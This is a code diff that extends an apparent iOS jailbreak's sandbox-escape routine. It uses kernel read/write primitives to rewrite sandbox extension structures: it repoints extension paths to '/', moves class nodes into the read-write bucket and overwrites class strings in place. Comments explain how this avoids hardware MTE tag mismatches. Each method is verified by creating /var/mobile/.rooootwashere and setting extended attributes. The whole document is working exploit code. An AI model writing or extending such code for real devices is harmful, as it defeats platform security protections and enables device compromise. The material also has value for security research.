@@ -18,6 +18,7 @@
 #include <dirent.h>
 #include <sys/stat.h>
 #include <sys/sysctl.h>
+#include <sys/xattr.h>
 #include <mach/machine.h>
 
 #include "lk_sbx.h"
@@ -246,6 +247,132 @@ static int sbx_escape_once(uint64_t self_proc) {
             proc_ro, ucred, label, sandbox, ext_set);
     if (!K(ext_set)) { sbx_log("ext_set invalid"); return -1; }
 
+    // Preferred path when the process already owns a read-write extension
+    // (bucket 0, e.g. its app-container extension): patch only that existing
+    // extension's path/length in place. No list pointers or class-string
+    // pointers are written, so hardware MTE tag stores stay consistent (#101).
+    uint64_t hdr0 = sbx_pac39(ds_kread64(ext_set + 0*8));
+    if (K(hdr0)) {
+        uint64_t ext0 = sbx_pac39(ds_kread64(hdr0 + 0x08));
+        for (int gi = 0; gi < 64 && K(ext0); gi++) {
+            uint64_t d0 = 0, l0 = 0;
+            if (ds_kread64_checked(ext0 + OFF_EXT_DATA, &d0) && K(d0) &&
+                ds_kread64_checked(ext0 + OFF_EXT_DATALEN, &l0) && l0 >= 1) {
+                uint64_t orig0 = 0;
+                (void)ds_kread64_checked(d0, &orig0);
+                sbx_log("bucket0 existing hdr=0x%llx ext=0x%llx data=0x%llx len=0x%llx",
+                        hdr0, ext0, d0, l0);
+                uint8_t pbuf[8] = { '/', 0, 0, 0, 0, 0, 0, 0 };
+                ds_kwrite(d0, pbuf, 8);
+                ds_kwrite64(ext0 + OFF_EXT_DATALEN, 1);
+                int fd0 = open("/var/mobile/.rooootwashere", O_WRONLY | O_CREAT | O_TRUNC, 0644);
+                sbx_log("test open /var/mobile/.rooootwashere fd=%d errno=%d (bucket0 existing)", fd0, errno);
+                if (fd0 >= 0) {
+                    // Verify xattr access too — container-class extensions
+                    // grant file I/O but not xattr ops (#148).
+                    errno = 0;
+                    int xr = setxattr("/var/mobile/.rooootwashere",
+                                      "com.apple.lara.sbxtest", "1", 1, 0, 0);
+                    int xe = errno;
+                    if (xr == 0) {
+                        removexattr("/var/mobile/.rooootwashere",
+                                    "com.apple.lara.sbxtest", 0);
+                    }
+                    close(fd0);
+                    unlink("/var/mobile/.rooootwashere");
+                    if (xr == 0) {
+                        sbx_log("escaped! (file+xattr verified)");
+                        return 0;
+                    }
+                    sbx_log("bucket0 file ok but xattr failed errno=%d; trying next method", xe);
+                }
+                ds_kwrite64(d0, orig0);
+                ds_kwrite64(ext0 + OFF_EXT_DATALEN, l0);
+            }
+            uint64_t nextExtRaw = 0;
+            if (!ds_kread64_checked(ext0 + 0x00, &nextExtRaw)) break;
+            uint64_t nextExt = sbx_pac39(nextExtRaw);
+            if (!K(nextExt) || nextExt == ext0) break;
+            ext0 = nextExt;
+        }
+    } else {
+        sbx_log("no bucket0 class node");
+    }
+
+    // Option A seed: ask libsandbox to issue + consume a real read-write
+    // extension for a probe directory in our container. The kernel then
+    // creates the bucket-0 class node and class string pointer with correct
+    // tags; we only patch that extension's path/length in place (no pointer
+    // synthesis, so hardware MTE stays consistent, #101).
+    {
+        typedef char *(*sbx_issue_fn)(const char *, const char *, uint32_t);
+        sbx_issue_fn issue = (sbx_issue_fn)dlsym(RTLD_DEFAULT, "sandbox_extension_issue_file_to_self");
+        if (!issue) issue = (sbx_issue_fn)dlsym(RTLD_DEFAULT, "sandbox_extension_issue_file");
+        if (!issue) {
+            sbx_log("seed: sandbox_extension_issue_file_to_self unavailable");
+        } else {
+            NSArray<NSString *> *docs = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES);
+            NSString *probeDir = docs.count ? [docs.firstObject stringByAppendingPathComponent:@"sbx_probe"] : nil;
+            if (probeDir.length) {
+                [[NSFileManager defaultManager] createDirectoryAtPath:probeDir withIntermediateDirectories:YES attributes:nil error:nil];
+                const char *probePath = probeDir.fileSystemRepresentation;
+                errno = 0;
+                char *tok = issue("com.apple.app-sandbox.read-write", probePath, 0);
+                if (!tok) {
+                    sbx_log("seed: issue failed errno=%d (%s)", errno, strerror(errno));
+                } else {
+                    int64_t handle = sandbox_extension_consume(tok);
+                    free(tok);
+                    if (handle < 0) {
+                        sbx_log("seed: consume failed handle=%lld errno=%d", (long long)handle, errno);
+                    } else {
+                        uint64_t newSet = sbx_pac39(ds_kread64(sandbox + OFF_SANDBOX_EXT_SET));
+                        uint64_t h0 = K(newSet) ? sbx_pac39(ds_kread64(newSet + 0*8)) : 0;
+                        uint64_t e0 = K(h0) ? sbx_pac39(ds_kread64(h0 + 0x08)) : 0;
+                        sbx_log("seed: issued handle=%lld newSet=0x%llx hdr0=0x%llx ext0=0x%llx",
+                                (long long)handle, newSet, h0, e0);
+                        for (int gi = 0; gi < 64 && K(e0); gi++) {
+                            uint64_t eh = 0, d0 = 0, l0 = 0;
+                            if (ds_kread64_checked(e0 + 0x08, &eh) && eh == (uint64_t)handle &&
+                                ds_kread64_checked(e0 + OFF_EXT_DATA, &d0) && K(d0) &&
+                                ds_kread64_checked(e0 + OFF_EXT_DATALEN, &l0) && l0 >= 1) {
+                                uint64_t orig0 = 0;
+                                (void)ds_kread64_checked(d0, &orig0);
+                                uint8_t pbuf[8] = { '/', 0, 0, 0, 0, 0, 0, 0 };
+                                ds_kwrite(d0, pbuf, 8);
+                                ds_kwrite64(e0 + OFF_EXT_DATALEN, 1);
+                                int fd0 = open("/var/mobile/.rooootwashere", O_WRONLY | O_CREAT | O_TRUNC, 0644);
+                                sbx_log("test open /var/mobile/.rooootwashere fd=%d errno=%d (seed extension)", fd0, errno);
+                                if (fd0 >= 0) {
+                                    errno = 0;
+                                    int xr = setxattr("/var/mobile/.rooootwashere",
+                                                      "com.apple.lara.sbxtest", "1", 1, 0, 0);
+                                    if (xr == 0) removexattr("/var/mobile/.rooootwashere",
+                                                              "com.apple.lara.sbxtest", 0);
+                                    close(fd0);
+                                    unlink("/var/mobile/.rooootwashere");
+                                    if (xr == 0) {
+                                        sbx_log("escaped! (seed, file+xattr verified)");
+                                        return 0;
+                                    }
+                                    sbx_log("seed file ok but xattr failed errno=%d", errno);
+                                }
+                                ds_kwrite64(d0, orig0);
+                                ds_kwrite64(e0 + OFF_EXT_DATALEN, l0);
+                                break;
+                            }
+                            uint64_t nextRaw = 0;
+                            if (!ds_kread64_checked(e0 + 0x00, &nextRaw)) break;
+                            uint64_t next = sbx_pac39(nextRaw);
+                            if (!K(next) || next == e0) break;
+                            e0 = next;
+                        }
+                    }
+                }
+            }
+        }
+    }
+
     // Option B: pick one existing class node in bucket 4 (read class), move only that node to bucket 0.
     uint64_t prev = 0, hdr = sbx_pac39(ds_kread64(ext_set + 4*8));
     int guard = 0;
@@ -296,9 +423,73 @@ static int sbx_escape_once(uint64_t self_proc) {
 
     const char *rw = "com.apple.app-sandbox.read-write";
     uint8_t cls[33]; memset(cls, 0, sizeof(cls)); memcpy(cls, rw, strlen(rw));
-    // Write exactly 33 bytes (4 qwords + NUL byte in low byte of qword 4),
-    // verify readback, and only then update hdr+0x10. A failed read returning
-    // data=0 previously wrote hdr+0x10=0x20 and panicked sandbox strcmp at FAR 0x20.
+    uint64_t oldClassPtr = 0;
+    if (!ds_kread64_checked(hdr + 0x10, &oldClassPtr) || !K(oldClassPtr)) {
+        sbx_log("old hdr class ptr invalid 0x%llx; aborting before hdr write", oldClassPtr);
+        return -1;
+    }
+
+    // Preferred path: overwrite the existing class-string allocation in place.
+    // hdr+0x10 keeps its kernel-created pointer and MTE tag (no synthesized
+    // tagged pointer that can mismatch hardware MTE tags on A19 Pro, #101).
+    // The old string is 26 chars + NUL; the new string is 32 chars + NUL. If
+    // the byte at +32 is already NUL (32-byte kalloc slot padding/next zero),
+    // write exactly the 32 chars and rely on that existing terminator.
+    uint64_t oldStr[4] = {0, 0, 0, 0};
+    int oldStrOk = 1;
+    for (int q = 0; q < 4; q++) {
+        if (!ds_kread64_checked(oldClassPtr + (uint64_t)q * 8, &oldStr[q])) { oldStrOk = 0; break; }
+    }
+    uint64_t oldTail32 = 0;
+    if (!ds_kread64_checked(oldClassPtr + 32, &oldTail32)) oldTail32 = 0xffffffffffffffffULL;
+    bool moved = false;
+    bool inPlaceTried = false;
+    if (oldStrOk && (oldTail32 & 0xffULL) == 0) {
+        inPlaceTried = true;
+        int wrote = 1;
+        for (int q = 0; q < 4; q++) {
+            uint64_t v = 0; memcpy(&v, cls + q * 8, 8);
+            if (!ds_kwrite64_checked(oldClassPtr + (uint64_t)q * 8, v)) { wrote = 0; break; }
+        }
+        for (int q = 0; q < 4 && wrote; q++) {
+            uint64_t got = 0, want = 0;
+            memcpy(&want, cls + q * 8, 8);
+            if (!ds_kread64_checked(oldClassPtr + (uint64_t)q * 8, &got) || got != want) wrote = 0;
+        }
+        if (wrote) {
+            sbx_log("class string written in-place at 0x%llx (existing NUL at +32)", oldClassPtr);
+            // Move the class node from bucket 4 (read) to bucket 0 (read-write).
+            uint64_t next = sbx_pac39(ds_kread64(hdr + 0x00));
+            if (prev) ds_kwrite64(prev + 0x00, next);
+            else ds_kwrite64(ext_set + 4*8, next);
+            uint64_t newhead = sbx_pac39(ds_kread64(ext_set + 0*8));
+            ds_kwrite64(hdr + 0x00, newhead);
+            ds_kwrite64(ext_set + 0*8, hdr);
+            moved = true;
+            uint8_t pbuf[8] = { '/', 0, 0, 0, 0, 0, 0, 0 };
+            ds_kwrite(data, pbuf, 8);
+            ds_kwrite64(ext + OFF_EXT_DATALEN, 1);
+            int fd_w = open("/var/mobile/.rooootwashere", O_WRONLY | O_CREAT | O_TRUNC, 0644);
+            sbx_log("test open /var/mobile/.rooootwashere fd=%d errno=%d (in-place class string)", fd_w, errno);
+            if (fd_w >= 0) {
+                close(fd_w);
+                unlink("/var/mobile/.rooootwashere");
+                sbx_log("escaped!");
+                return 0;
+            }
+            // Restore the original class string before trying the fallback.
+            for (int q = 0; q < 4; q++) ds_kwrite64_checked(oldClassPtr + (uint64_t)q * 8, oldStr[q]);
+        } else {
+            for (int q = 0; q < 4; q++) ds_kwrite64_checked(oldClassPtr + (uint64_t)q * 8, oldStr[q]);
+        }
+    }
+    if (!inPlaceTried) {
+        sbx_log("in-place class string unavailable (oldTail32=0x%llx); using class buffer", oldTail32);
+    }
+
+    // Fallback: write the new class string into the existing extension data
+    // allocation and repoint hdr+0x10. Needed when the old string's +32 byte
+    // is not NUL (no room for the longer class name without a pointer swap).
     for (int q = 0; q < 4; q++) {
         uint64_t v = 0; memcpy(&v, cls + q * 8, 8);
         if (!ds_kwrite64_checked(classPtr + (uint64_t)q * 8, v)) {
@@ -317,11 +508,17 @@ static int sbx_escape_once(uint64_t self_proc) {
             return -1;
         }
     }
-    uint64_t oldClassPtr = 0;
-    if (!ds_kread64_checked(hdr + 0x10, &oldClassPtr) || !K(oldClassPtr)) {
-        sbx_log("old hdr class ptr invalid 0x%llx; aborting before hdr write", oldClassPtr);
-        return -1;
+    if (!moved) {
+        uint64_t next = sbx_pac39(ds_kread64(hdr + 0x00));
+        if (prev) ds_kwrite64(prev + 0x00, next);
+        else ds_kwrite64(ext_set + 4*8, next);
+        uint64_t newhead = sbx_pac39(ds_kread64(ext_set + 0*8));
+        ds_kwrite64(hdr + 0x00, newhead);
+        ds_kwrite64(ext_set + 0*8, hdr);
     }
+    uint8_t pbuf[8] = { '/', 0, 0, 0, 0, 0, 0, 0 };
+    ds_kwrite(data, pbuf, 8);
+    ds_kwrite64(ext + OFF_EXT_DATALEN, 1);
     if (!ds_kwrite64_checked(hdr + 0x10, classPtr)) {
         sbx_log("hdr class ptr write failed; restoring 0x%llx", oldClassPtr);
         ds_kwrite64_checked(hdr + 0x10, oldClassPtr);
@@ -334,20 +531,8 @@ static int sbx_escape_once(uint64_t self_proc) {
         ds_kwrite64_checked(hdr + 0x10, oldClassPtr);
         return -1;
     }
-
-    uint64_t next = sbx_pac39(ds_kread64(hdr + 0x00));
-    if (prev) ds_kwrite64(prev + 0x00, next);
-    else ds_kwrite64(ext_set + 4*8, next);
-    uint64_t newhead = sbx_pac39(ds_kread64(ext_set + 0*8));
-    ds_kwrite64(hdr + 0x00, newhead);
-    ds_kwrite64(ext_set + 0*8, hdr);
-
-    uint8_t pbuf[8] = { '/', 0, 0, 0, 0, 0, 0, 0 };
-    ds_kwrite(data, pbuf, 8);
-    ds_kwrite64(ext + OFF_EXT_DATALEN, 1);
-
     int fd_w = open("/var/mobile/.rooootwashere", O_WRONLY | O_CREAT | O_TRUNC, 0644);
-    sbx_log("test open /var/mobile/.rooootwashere fd=%d errno=%d", fd_w, errno);
+    sbx_log("test open /var/mobile/.rooootwashere fd=%d errno=%d (class-ptr fallback)", fd_w, errno);
     if (fd_w >= 0) {
         close(fd_w);
         unlink("/var/mobile/.rooootwashere");
